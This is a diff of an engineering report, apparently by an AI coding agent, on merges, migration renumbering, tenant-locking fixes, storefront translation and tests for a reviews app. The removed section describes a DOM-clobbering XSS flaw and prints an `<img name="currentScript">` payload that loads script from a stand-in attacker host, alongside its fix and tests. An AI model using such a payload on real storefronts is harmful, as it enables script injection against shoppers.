@@ -1,217 +1,142 @@
-# REPORT: Wave 2 integration and gate fixes (`parity/wave2-integrated`)
+# Release candidate report: `parity/release-rc`
 
-## R2 surgical patch (`5ba9338`)
+## Result
 
-### Result
+The work in §1–§5 is done and committed.
 
-The three blockers and the polish items are fixed in one code commit, `5ba9338`. All seven checks pass, run one at a time on that commit. `RECEIPT.md` has the commands and counts. Nothing is pushed or merged. `main` is untouched.
+- **Merge:** I merged `origin/main` `b2c259a` (PR #81, #82, #83) into the parity line.
+- **Rollups:** I made attribution rollups incremental with a per-tenant watermark.
+- **Inactive tenants:** I closed the remaining inactive-tenant reads.
+- **Storefront language:** the storefront widgets and the hosted form now speak the shopper's language.
+- **Checks:** all §6 checks pass on `e3f4023`, with 0 test failures. See `RECEIPT.md`.
+- **Not done:** nothing was pushed, merged or deployed. `main` is untouched.
 
-- Backend: 255 test files, 5,036 passed, 33 skipped, 0 failed. That is 15 more tests than R1, all new in this patch.
-- Studio: 1,528 passed, 0 failed (one new test).
-- Storefront script: 24,545 gzip bytes. The limit is 25,000.
-- One brief item is not done, by the brief's own condition: the runtime role check. See below.
+One target was missed: the widget script has 242 bytes of headroom, not the 300 the brief aimed for. It is still under the 25,000-byte limit.
 
-Each new test failed on the old code before I wrote the fix. The red output is summarized under each blocker.
+Every new behavior and fix has a test that failed first. The exceptions are in "Regression-only tests" below.
 
-### Blocker 1: forms loader clobbering (XSS)
+## §1 Merge (`6d504ff`)
 
-- **What was wrong.** A page element can stand in for `document.currentScript` or `window.ArchwayReviewsForms`. With `<img name="currentScript" src="https://evil.example/x.js">`, the loader built the chunk URL from the image and injected a script from that host. With `<div id="ArchwayReviewsForms">`, the loader took the element for the forms API. The forms chunk also kept the element, because it used `??=`.
-- **Fix in `lazy-forms-remote.ts`:**
-  - It uses `currentScript` only when it is an `HTMLScriptElement` of this document.
-  - It builds the chunk URL in a `try/catch`. It accepts the URL only when it is https or on the page's origin.
-  - With no trusted URL, `load()` rejects before it makes a promise, so `pending` is never set. Every click fails cleanly and adds no script.
-  - `isFormsApi` checks the shape of `window.ArchwayReviewsForms`. An element is ignored.
-  - The script uses `addEventListener` with `{ once: true }`. The two oxlint warnings are gone.
-- **Fix in `forms-entry.ts`.** It always sets `window.ArchwayReviewsForms = FORMS`.
-- **Type.** `Window.ArchwayReviewsForms` is now `unknown`. Code must check it before use.
-- **Tests.** `packages/reviews-widgets/test/lazy-forms-remote.test.ts`, 11 tests. They cover a clobbered `currentScript` (an `<img>`, a plain object, a script of another document), refused bases (http on another origin, `javascript:`, `data:`, an inline script), allowed bases (https, same origin) with a retry after a failed load, a clobbered global in the loader, and the entry overwriting a clobbered global.
-- **Red on the old code.** 6 of 11 failed. The old loader injected a script for all three clobbered `currentScript` cases and for the http base. It used the `<div>` as the forms. The entry kept the `<div>`.
-- **Built output.** The rebuilt `archway-reviews.js` contains the `instanceof HTMLScriptElement`, the origin check and the `load` listener. The forms chunk ends with `window.ArchwayReviewsForms=...`.
+- **PR #81 and #83 files:** `0032` and `0033` are byte-identical to main. Their tests pass unchanged.
+- **Grant script:** `scripts/grant-app-role.sql` keeps both sides. That means main's `REVOKE TEMPORARY`, and every parity table, including the new `attribution_rollup_state`.
+- **Renumbering:** the nine parity migrations are now `0034`–`0042`. There are 43 files, because two share the number `0020`, as before. A fresh database applies them in order. The new scale test checks this.
+- **Brief names vs disk names:** three source names in the brief did not match the disk.
+  - `0032_w0a_reminders_and_auto_coupons`, `0034_w1b_helpfulness_abuse_and_filters` and `0036_w1d_sms_suppression_and_qr` were the names on disk.
+  - I matched them to the brief by wave.
+  - I used the brief's target names (`0034_w0a_reminder_and_coupon_automation`, `0036_w1b_public_filters_helpfulness_abuse`, `0038_w1d_sms_collection_and_suppression`).
+- **0035:** now holds only `decision_reverts_target`, `review_decided_state_submitted` and `review_decided_product_submitted`.
+- **Stale references:** I updated old migration names in code, comments and tests. There were nine files.
+- **Decided-reviews query:**
+  - PR #83's index test failed after the merge. The planner turned the parity `exists (…)` check into a hashed semi-join with a sequential scan of `decision`.
+  - `src/store/decided-reviews.ts` now uses `join lateral (… limit 1)`. That forces an index probe per review. The result rows are the same.
+  - The PR #83 tests and the parity decided-reviews tests pass.
+- **Studio:** I kept PR #82's features: OIDC passthrough, shell chrome, Shadow banner, `Intl.NumberFormat` counts, Day-0 strip. I also kept our Reviews layout: "All reviews" first, "Needs review (N)", Collect, Catalog & feeds, AttributionCard, and no "Decided" label.
+  - I removed `defaultReviewsTab` from `shell-chrome.ts`. The Reviews page now always opens on All reviews, so nothing used it.
+  - The tab count pill is PR #82's markup. It now shows for any count, including 0.
+  - Changed tests:
+    - `w15-studio-ux-passthrough.test.tsx` (PR #82): I removed the 4 `defaultReviewsTab` assertions and renamed two tests. The "Published & decided" label became "All reviews".
+    - `reviews-ia-overhaul.test.tsx` (ours): it now reads the pill.
 
-### Blocker 2: lock order in erasure and shop/redact (deadlock)
+## §2 Attribution rollup watermark
 
-- **What was wrong.** `finalizeErasure` did not lock the tenant row. It locked `product_ai_refresh_state` and then `product_ai_topic`. The last step of shop/redact locks the tenant row, then deleted `product_ai_topic` before `product_ai_refresh_state`. The two orders can deadlock.
-- **Fix.** `finalizeErasure` now calls `lockTenantState` first (`FOR SHARE`, no refusal of an inactive tenant). Shop/redact itself finalizes erasures, so a refusal would break it. Shop/redact now deletes summary, then refresh state, then topics. That is the order `finalizeErasure` and `saveTopics` use.
-- **Test.** New test in `test/service/w2b-ai-topics.test.ts`. It uninstalls the shop and requests shop/redact. A second connection holds the tenant row `FOR UPDATE`, as shop/redact does. The test starts `finalizeErasure` and waits until it blocks on a lock. Then the second connection takes the AI summary, refresh state and topic rows with `NOWAIT`. That works only if the waiting finalization holds none of them. After the release, the finalization finishes and the review is scrubbed.
-- **Red on the old code.** The test failed with "no backend ever waited on a lock". The old finalization never waited for the tenant row.
+- **New table:** `0040` adds `attribution_rollup_state` (tenant, `watermark_at`). It has RLS (enabled and forced), the tenant policy, inline grants guarded by `pg_roles`, and the grant script. Shop redaction deletes it.
+- **What a pass scans:** `refreshDailyRollups` reads the watermark. The default is now − 40 days. It scans only engagement and order rows stamped after the watermark, so an idle tenant costs one indexed probe.
+- **Which days it recounts:** a day is recounted when one of these is true:
+  - it has no rollup;
+  - it has a row stamped after its last recount;
+  - it has a row stamped up to 5 minutes before its last recount, and 5 minutes have passed since that recount. This re-read happens once, for rows that committed late.
+- **Advancing the watermark:** after a pass under the 45-day cap, the watermark becomes now − 10 minutes. A capped pass leaves it as it was. Removing or cancelling an attributed order still recounts its day directly and never moves the watermark.
+- **Lock order:** tenant row first.
+- **Indexes:** the existing indexes on `(tenant_id, received_at)` and `(tenant_id, attributed_at)` cover the scans. No new index was needed.
+- **Tests (PG18):**
+  - The first pass sets the watermark, and the next pass refreshes 0 days.
+  - A new event or order refreshes only its own day.
+  - A cancellation on an older day is recounted and leaves the watermark as it was.
+  - A 60-day backlog goes 45 → 15 → 0, and the watermark is unset after the first, capped, pass.
+- **One test change:** an existing attribution test now moves its frozen clock 1 minute before a later order, so the two stamps no longer tie.
 
-### Blocker 3: reads for an uninstalled or redacting shop (GDPR leak)
+## §3 Hardening
 
-- **What was wrong.** The public key cache keeps a shop's tenant id for up to 60 seconds. Five read helpers did not check that the tenant is active: `productSummary`, `productRatings`, `storeSummary` (`src/store/public.ts`), `findSummary` and `attributeSummary` (`src/store/qa-and-ai.ts`). A topic or filtered product page, the ratings batch, the store page, the AI summary, the attribute counts and the widget bundle kept showing the shop's data.
-- **Fix.** Each of the five now has the active-tenant condition in the same statement. In `public.ts`, one `activeTenant(ref)` function builds it, and `wherePublished` uses it too. In `qa-and-ai.ts`, the existing `activeTenant` constant moved up so both new uses can share it.
-- **Callers I checked.** The AI summary writers call `findSummary` only after they check or lock an active tenant. `rating-sync.ts` calls `productSummary`, but it does not write to the host for an uninstalled shop. Neither changes behavior for an active shop.
-- **Test.** New file `test/service/inactive-tenant-public-reads.test.ts`, one case for uninstall and one for shop/redact. Each builds a shop with reviews, a store review, an attribute, topic chips and an AI summary. It warms the key cache and checks that every read shows the data. Then it deactivates the shop, checks that the key still resolves from the cache, and checks that the topic page and the filtered page have no reviews and a zero summary, the ratings are zero, the store summary is zero, the AI summary is null, the attributes are empty, and the widget bundle is empty.
-- **Red on the old code.** Both cases failed on the first post-uninstall check: the topic page summary still had `count: 4`.
+- **Public reads:** `publishedReviewWithExtras` and `publishedMediaItem` now check that the tenant is active.
+  - `0042` replaces `fetch_published_questions` with the `0029` body plus the same active-tenant check.
+  - Its signature, `security invoker`, `search_path` and grants are unchanged.
+  - The inactive-tenant test now covers a single review, media and questions.
+- **Sampling:**
+  - `listCampaigns`, `getCampaign` and `listRecipients` refuse an uninstalled or redacting shop.
+  - In `0042`, the tenant FKs on `sampling_campaign` and `sampling_recipient` are now `on delete cascade`. A catalog test checks this.
+- **Regression-only tests:** these passed on the first run, because the code already behaved correctly. To prove each test catches a regression, I removed the guard it protects, saw it fail, and restored the code.
+  - W2-C delivery after a claim:
+    - question erasure skips the delivery and sends an empty payload;
+    - a deleted connector sends nothing;
+    - a disabled connector leaves the row pending. Removing the `enabled` check fails this test.
+  - `handleCustomerRedact` locks the tenant row before any request or order row. Removing `lockTenantState` fails this test.
+  - The AI topic worker saves and queues nothing when the shop uninstalls during the model call. Removing `assertTenantActive` in `generate()` fails this test.
 
-### Polish
+## §4 Storefront and hosted-form language
 
-1. **Showcase at 390px.** `h2`, `p` and `code` now have `overflow-wrap: anywhere`. A new test in `showcase-mobile.test.ts` checks the computed value on all three. It failed before the CSS change. `examples/widgets-showcase.html` is rebuilt.
-2. **`.done`.** The empty root file is removed.
-3. **Studio translate control.** `ReviewDrawer.tsx` renders `<TranslateReview>` only when `item.state === "published"`. A new test in `apps/admin/test/r1-reviews-views.test.tsx` checks published, rejected and unpublished. It failed before the change.
-4. **Runtime role check. Not changed.** The brief says to add `review_translation_lease` if other Wave 2 tables are checked there. None are. `databaseRoleProblems` checks four objects, all from before Wave 2: `product_rating_sync_state`, `shop_app_sync_lease`, `moderation_alert` (0027) and `product_ai_summary_generation_seq` (0028). The lease table has inline grants in 0037 and is in `scripts/grant-app-role.sql`. If you want it checked anyway, it fits the `shop_app_sync_lease` pattern (select, insert, update, delete).
+- **Liquid:** all 6 element blocks pass `locale="{{ request.locale.iso_code | escape }}"`. That is 7 tags, because the star badge has two.
+  - The `reviews-core` app embed writes `<script type="application/json" data-archway-i18n>` once per page, before `archway-reviews.js`.
+  - It holds 18 strings from `archway_reviews.widget.*`. Each one uses `| t | json` with the same `<`/`>` escapes as the config script.
+- **Theme locale files:** all 20 have the 18 keys. The 19 non-English files are translated. A test checks that every key is present, non-empty, free of markup and different from English.
+- **Widgets:** a new `t(key, fallback)` in `elements/i18n.ts`.
+  - It parses the JSON inside `try`, and parses again only if the script text changes.
+  - It reads only the 18 listed keys, and only the dictionary's own non-empty string values. So `__proto__`, `constructor` and non-strings are ignored.
+  - Results go into text nodes and attributes only.
+  - The forms chunk uses it too, for the form heading and the Ask a question label.
+  - The key list (`I18N_KEYS`) lives in the widgets `locales.ts`. The build drops it from the bundle.
+- **Widget tests:**
+  - French, Spanish and Arabic chrome, with Arabic laid out right to left.
+  - English fallback when the dictionary is missing or malformed.
+  - Prototype keys and non-strings are ignored.
+  - Markup in a dictionary string stays text.
+  - The star badge and the form heading are translated.
+- **Changed W1-A test:** `widgets-w1a-theme.test.ts` exempted only the first JSON script from its `| escape` rule. It now exempts every JSON script. The JSON scripts use `| json` plus escapes instead, and the new theme test checks that.
+- **Size:** `archway-reviews.js` grew from 24,545 to 24,758 gzip bytes. That is 242 bytes under the limit, short of the 300-byte aim.
+  - The only cheap saving I found was stripping CSS newlines at build time, worth about 64 bytes.
+  - I did not change the build for it.
+- **Hosted form:**
+  - `FormStrings.answers` is now required, so every locale must define it.
+  - Each of the 18 locales has a message for:
+    - a missing required answer;
+    - an invalid option;
+    - a scale value out of range;
+    - too many picks;
+    - other problems.
+  - Each locale also has "choose up to N" and the summary line.
+  - Tests cover all locales, plus exact checks for es, fr, de, ja and ar, and the rendered Spanish form.
+  - Pointing Spanish back at English makes the form test fail.
 
-### What I did not check
+## §5 Scale test
 
-- I did not open the showcase in a real browser at 390px. The test checks the computed CSS in happy-dom. The 20px overflow from the brief's Playwright run is not re-measured.
-- I did not load the forms chunk from a real Shopify theme. The loader tests run in happy-dom and capture the appended script instead of fetching it.
-- The lock-order test proves that `finalizeErasure` waits for the tenant row before it takes the AI rows. It does not reproduce a deadlock between two real processes.
+`test/store/release-migration-scale.test.ts`:
 
-### What is left
+- **Fresh migration:** it migrates a fresh PG18 database through `0001`–`0042`. A second run applies nothing.
+- **App role:** it checks that `reviews_app` can submit and moderate, but cannot truncate or create temp tables.
+- **Load:** it seeds 10,000 decided reviews per tenant for two tenants, plus 40 days of engagement.
+- **Decided page:** the plan has no sequential scan on `decision` or `review`. The median is under 250 ms.
+  - During development I measured about 100 ms.
+- **Rollups:** the first pass covers at least 40 days. After that, a pass refreshes 0 days with a median under 50 ms.
+  - I measured about 3 ms.
 
-- The runtime role check (polish item 4), if you want it despite the condition.
-- Everything in R1's "What is left", except the two `lazy-forms-remote.ts` lint warnings and the role check note, which this patch settles. oxlint now reports 63 warnings, 0 errors.
+## Decisions to review
 
-## R1: Wave 2 integration
+- **"Max length" in §4.3:** custom questions have no free-text kind, so there is no text-length error. I read "max length" as the most options a shopper may pick (`too_many_selections`).
+- **English text on English stores:** with the theme dictionary present, the hub's empty state says "No reviews yet" instead of "No reviews yet. Be the first to write one."
+  - The list widgets also drop the final period.
+  - Without the dictionary, the text is as before.
+- **Strings left in English:** some aria-labels are still English, such as "Helpful (N)" on the vote buttons. So are some phrases outside the 18 keys, such as "Translated from … by AI" and "Load more".
+- **Migrations edited in place:** I edited `0040` and `0042` in place, as the brief asked. No released database has them, because main ends at `0033`.
+  - A database built from `parity/wave2-integrated` recorded the old names, `0038`–`0040`.
+  - The renumbering means such a database must be rebuilt rather than migrated forward.
+- **Late commits:** an independent review raised one limit. It is not new.
+  - Rollups assume a row commits within about 5 minutes of its stamp. That assumption existed before this work.
+  - The watermark trails by 10 minutes, so the binding limit is still that 5-minute rule.
+  - A row that commits later than that can leave its day's rollup low until the day changes again.
 
-### Result
+## Not checked
 
-The branch is built and the gate fixes in the brief are in. All seven §8 checks pass with 0 test failures. `RECEIPT.md` has the exact commands and counts. Nothing is pushed or merged. `main` is untouched.
-
-- Backend: 253 test files, 5,021 tests passed, 33 skipped (skipped before this work too), 0 failed.
-- Studio: 62 files, 1,527 tests passed, 0 failed.
-- Storefront script: 24,418 gzip bytes against the 25,000 limit. The forms chunk is a separate file of 5,728 gzip bytes. It loads only when a shopper opens a form.
-
-Some items are open. They are listed under "What is left". None of them fails a check.
-
-### What I did
-
-#### §1 Merges
-
-I started from `parity/wave1-integrated` and merged five branches with `--no-ff`, in the brief's order:
-
-1. `feat/studio-reviews-ia-overhaul` (`c049329`);
-2. W2-A, `feat/parity-w2a-i18n-translation`, migration 0037 (`b1ee96b`);
-3. W2-B, `feat/parity-w2b-ai-topics-attribution`, migration 0038 (`7673d2e`);
-4. W2-C, `feat/parity-w2c-ecosystem-integrations`, migration 0039 (`eb2fd7b`);
-5. W2-D, `feat/parity-w2d-enterprise-syndication-sampling`, migration 0040 (`5fa9c0b`).
-
-After the W2-A merge, one fix commit (`ba44d07`) repaired the hosted form script and the custom-question messages and did the §2 Studio polish.
-
-I checked migrations 0032 to 0040:
-
-- Every new table has row-level security and inline grants to `reviews_app`.
-- I added the missing inline grant for `custom_question_definition` to 0035 (W1 advisory).
-- `scripts/grant-app-role.sql` grants on every table and refuses to run when `reviews_app` is a superuser or has BYPASSRLS.
-
-#### §2 Studio polish
-
-- Page titles, ReviewCard classes, `aria-hidden` on the numeric rating, the "Needs review" and "Q&A" labels, and `validTab` are done.
-
-#### §3 to §6 Gate fixes
-
-Four agents did one wave each. I read their diffs, and a separate review agent read them again. Main changes:
-
-- **W2-A (translation):**
-  - A lease table, `review_translation_lease`, in 0037.
-  - Translation runs in two short transactions. No database connection is held during the model call.
-  - At most 4 model calls run at once. A busy call gets 503 `ai_unavailable` with `retry-after: 5`.
-  - Only the published revision is translated. The rating is not sent to the model.
-  - Shadow mode fences all three AI providers.
-- **W2-B (AI topics and attribution):**
-  - Grants in 0038. The tenant row is locked first on every write.
-  - Each rollup day has its own watermark.
-  - Topics are shown only when their input hash matches the published reviews.
-  - Summaries need at least 3 reviews. Cancelled orders are not attributed.
-- **W2-C (integrations):**
-  - Grants and a `lifecycle_generation` column in 0039.
-  - Unknown settings keys are refused.
-  - Deliveries and Flow actions are fenced against uninstall at claim and at send.
-  - URLs with a query string are refused, not redacted.
-- **W2-D (syndication and sampling):**
-  - Every sampling transaction checks that the tenant is active.
-  - Campaign metrics count published reviews only.
-  - 0040 adds the incentive disclosure to shared reviews.
-  - SFTP fields are validated, and `--` comes before the destination.
-  - The disclosure check is stricter. A sample submission over 32 KiB gets 413.
-
-#### Fixes from the review of the gate fixes
-
-The review agent (opus) reported 8 findings. I checked each one in the code. I fixed 6 and left 2, with reasons.
-
-1. **Fixed. The sampling disclosure check could be bypassed.** "whatever you think glowing reviews are appreciated" passed, because the neutral lead-in swallowed "glowing". The lead-in now stops before every sentiment word. Two new test cases cover this.
-2. **Fixed. A deadlock in customer redaction.** `customers/redact` locked request and delivery rows before the tenant row. `app/uninstalled` locks the tenant row first. Both now lock the tenant row first: `handleCustomerRedact`, and the `scrubOrderRecords` step in `host-bridge.ts` and `shopify-shell-bridge.ts`. No test reproduces the deadlock. The existing redaction tests pass.
-3. **Not fixed. The attribution rollup refresh reads 40 days of rows on every worker tick.** It is correct but slow for a large shop. A real fix needs a stored per-tenant watermark, so a schema change. I did not change a merged migration at the gate. See "What is left".
-4. **Fixed. AI topic chips had no AI label.** The chip row now starts with "AI-suggested topics:". Its label is "Filter by AI-suggested topic". A test checks the text.
-5. **Fixed. `moderateQuestion` did not check the tenant.** It now refuses an inactive tenant and sends no event. A new test covers this. The two Q&A erase paths now lock the tenant row first, without refusing an inactive tenant.
-6. **Fixed. Sampling invites could be mailed after an uninstall.** The check just before the send now also locks the tenant. If the tenant is inactive, nothing is mailed, the batch stops, and the leases run out. A new test uninstalls the tenant between the claim and the send. The "mark failed", "opted out", "invited" and "submitted" writes now lock the tenant row first, without refusing an inactive tenant.
-7. **Fixed. The insights worker could send review text to the model after an uninstall.** The reviews read before the model call now checks the tenant. There is no new test: there is no hook between the two reads.
-8. **Not fixed (low). Shadow mode uses AI rate budget.** Shadow mode is for trial runs only. Using the budget there acts the same as real traffic.
-
-#### A test that failed only under full load
-
-`moderation-alerts` "reads the time after the tenant lock" failed in two full runs and passed alone. I found the cause. After every review, W2-C starts `integrations.enqueueForEvent` without waiting for it. That call locked the tenant row even for a shop with no connector. Under load it ran late, waited on the test's tenant lock, and the test counted two waiters instead of one.
-
-The fix is in the product, not the test. `planForEvent` now returns before the tenant lock when the shop has no enabled connector. Such a shop writes nothing, so it needs no lock. This also removes one tenant lock from every review and question for most shops. Shops with a connector take the same locks as before.
-
-#### §7 Storefront
-
-The `<archway-reviews>` element now shows the Wave 2 features:
-
-- **Language (W2-A):**
-  - The element asks for reviews in the shopper's language. That is the `locale` attribute, or else the page's `<html lang>`. `translate="false"` turns this off.
-  - A translated review says "Translated from {language} by AI". A "Show original" button swaps to the original text with the right `lang` and `dir`.
-  - The widget region gets `dir="rtl"` for Arabic and Hebrew.
-  - A review marked as translated but without its original text is dropped. Showing it would hide the original.
-  - JSON-LD uses the original text and its language.
-- **Topics and beacons (W2-B):**
-  - Topic chips filter the list (`show-topics`).
-  - The element sends `widget_viewed`, `filter_used`, `review_clicked`, `qa_viewed` and `media_opened` to `POST /v1/:pk/telemetry`, batched. `telemetry="false"` turns this off.
-  - On Shopify, the first interaction writes the cart attribute used for attribution.
-- **Free product (W2-D):** a sampling review shows "Received free product in exchange for an honest review" instead of the generic badge.
-
-**Bundle size.** With these features the script was 25,514 gzip bytes, over the limit. I moved the two forms (write a review, ask a question) and their CSS into a separate chunk, `archway-reviews-forms.js`:
-
-- In the storefront script, `lazy-forms-remote.ts` loads the chunk from the same folder as the main script the first time a shopper opens a form. A failed load shows "could not load. Try again." and the next click retries.
-- The ESM build, the showcase and the tests include the forms directly. An esbuild plugin swaps the module for the storefront script only.
-- `pnpm build:widgets --check` checks both files. The chunk is committed to the theme extension's `assets/` folder.
-
-**Showcase.** The 390px overflow is fixed with `grid-template-columns: minmax(0, 1fr)` and `min-width: 0`. A test checks both rules.
-
-#### §7 W1 advisories
-
-- 0035 now has inline grants (see §1).
-- `src/api/webhooks.ts` fails closed. With no `senderBindings`, an inbound SMS webhook gets 403 `sender_not_bound`. A new test covers this.
-- `auth/` is in the `STOREFRONT_KEY` lookahead (done in an earlier commit).
-- `langAttrs` in the SSR core compares the primary language subtag, so `ar-EG` is right-to-left.
-
-#### §7 Studio structure
-
-`routes.ts` now has the brief's structure:
-
-- Overview, with the attribution card.
-- Reviews: All reviews, Needs review, Q&A.
-- Widgets: Display, Theme Builder, Install. Theme Builder holds colors, style and sections. Display holds the reviews, search, sync and language settings.
-- Collect: Schedule, Email template, SMS, Coupons, QR codes, Custom questions. SMS moved here from Settings. Custom questions moved here from Settings.
-- Checkout CRO.
-- Catalog & feeds: Import, Product groups, Feeds, Sampling.
-- Activity log.
-- Settings: Setup, Moderation, Integrations, Billing, Config.
-
-Old links still work. `settings/questions` opens `collect/questions`. The old tab names `questions`, `sms` and `theme` resolve. A new test file, `w2-studio-ia.test.tsx`, checks the structure and the redirects.
-
-### What I checked
-
-- All seven §8 checks, in order, on the final tree. See `RECEIPT.md`.
-- The review agent's 8 findings, each against the code.
-- Tests for each fix that has a test hook (findings 1, 4, 5 and 6, and the webhook fail-closed rule).
-
-### What I did not check
-
-- I did not open the storefront in a real browser. The 390px fix and the RTL layout were checked in happy-dom only.
-- I did not load the forms chunk from a real Shopify theme. The loader reads `document.currentScript.src`. That works for a normal `<script src>` tag, which is how the Liquid block loads it.
-- No test reproduces the redaction deadlock (finding 2) or the worker uninstall race (finding 7).
-- I did not run the migrations against a production-sized database.
-
-### What is left
-
-- **Rollup refresh cost (finding 3).** `refreshDailyRollups` reads all engagement and attributed-order rows of the last 40 days, for each active tenant, on every worker tick and on each attribution summary read. Proposed fix: store a per-tenant watermark, and advance it only after a pass that refreshed fewer days than its limit.
-- **Shadow mode budget (finding 8).** Low. Skip `spend()` when the provider is the shadow one, if this matters for trials.
-- **Sampling reads.** `listCampaigns`, `getCampaign` and `listRecipients` do not check the tenant. They only read.
-- **W2-C gaps the agent reported.** Question erasure does not wait for leased deliveries. Deleting a connector is not fenced against an in-flight delivery.
-- **W2-A gap the agent reported.** `checkDatabaseRole` does not list the new lease table.
-- **Element text is English only.** The element chrome ("Show original", "AI-suggested topics", button labels) is not translated. Review text is.
-- **Custom-question messages.** In a non-English hosted form, custom-question error messages fall back to English.
-- **The Liquid block passes no `locale` attribute.** The element uses the page's `<html lang>`, which Shopify themes set.
-- **Lint warnings.** oxlint reports 65 warnings and 0 errors. W1 had 21. Most of the new ones come from the W2 lanes' test files. Two are in the new `lazy-forms-remote.ts` (`onload` instead of `addEventListener`).
-- **Nothing is pushed.** The work is in two local commits on `parity/wave2-integrated`: `5bcdbc6` (code) and the docs commit after it.
-- **Git config.** I set `merge.conflictStyle=diff3` in the shared repository config during the merges. I unset it at the end.
+- No Shopify CLI, `theme-check` or real storefront is available here. I checked the Liquid only with static tests, not by rendering it.
+- No native speaker reviewed the translations. They follow the terms each locale file already used.
+- I did not upgrade an existing database that ran the old migration names.
+- I did not open Studio or the widgets in a browser. No browser is installed.
+- The timings in the scale test were measured on this droplet only.
